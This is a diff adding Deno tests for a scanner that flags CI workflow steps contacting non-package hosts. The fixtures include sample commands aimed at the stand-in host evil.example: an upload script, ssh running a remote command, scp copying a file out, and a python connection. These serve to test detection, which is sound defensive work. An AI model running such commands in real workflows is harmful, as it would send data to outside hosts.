@@ -2159,3 +2159,93 @@ Deno.test("dotted quoted arguments of commands that name no host are silent", ()
   );
   expectSilent(diffOf(WF, ["      - run: dir=\"$(dirname 'foo.bar')\""]));
 });
+
+Deno.test("a quoted host on a later row of a multi-line call fires", () => {
+  const reason =
+    "the quoted call argument `evil.example` reads as a host that is not a package host";
+  expectFinding(
+    diffOf(WF, [
+      "      - run: |",
+      '          python -c "import x; x.open_conn(',
+      "            'evil.example', 443)\"",
+    ]),
+    WF,
+    4,
+    reason,
+  );
+  // A comment row between the opening row and the host row keeps the call open.
+  expectFinding(
+    diffOf(WF, [
+      "      - run: |",
+      '          python -c "import x; x.open_conn(',
+      "          # the peer is fixed below",
+      "            'evil.example', 443)\"",
+    ]),
+    WF,
+    5,
+    reason,
+  );
+});
+
+Deno.test("a call closed on an earlier row or left open on a name row is not carried into the next row", () => {
+  expectSilent(diffOf(WF, [
+    "      - run: |",
+    '          python -c "import x; x.open_conn(',
+    "            'safe', 443)\"",
+    '          dotnet test "MyApp.Tests"',
+  ]));
+  expectSilent(diffOf(WF, [
+    "      - name: Upload the report(",
+    '        run: dotnet test "MyApp.Tests"',
+  ]));
+});
+
+Deno.test("a quoted host assigned to a variable fires", () => {
+  expectFinding(
+    diffOf(WF, ["      - run: |", "          host = 'evil.example'"]),
+    WF,
+    3,
+    "evil.example",
+  );
+  expectFinding(
+    diffOf(WF, ['      - run: HOST="evil.example"; ./upload.sh "$HOST"']),
+    WF,
+    2,
+    "evil.example",
+  );
+});
+
+Deno.test("a comparison, a version or a package-host assignment is not a host", () => {
+  expectSilent(diffOf(WF, [
+    '      - run: if [ "$NAME" == "evil.example" ]; then exit 1; fi',
+  ]));
+  expectSilent(diffOf(WF, [
+    '      - run: if [ "$A" != "b.example" ]; then exit 1; fi',
+  ]));
+  expectSilent(diffOf(WF, ['      - run: VERSION="1.2.3" make build']));
+  expectSilent(
+    diffOf(WF, ['      - run: REG="registry.npmjs.org" npm publish']),
+  );
+});
+
+Deno.test("a host-only network tool given a bare host fires; echoing it is silent", () => {
+  expectFinding(
+    diffOf(WF, ["      - run: ssh evil.example 'cat x'"]),
+    WF,
+    2,
+    "no literal host could be read",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: scp f user@evil.example:/tmp/f"]),
+    WF,
+    2,
+    "no literal host could be read",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: dig evil.example"]),
+    WF,
+    2,
+    "no literal host could be read",
+  );
+  expectSilent(diffOf(WF, ["      - run: echo ssh evil.example"]));
+});
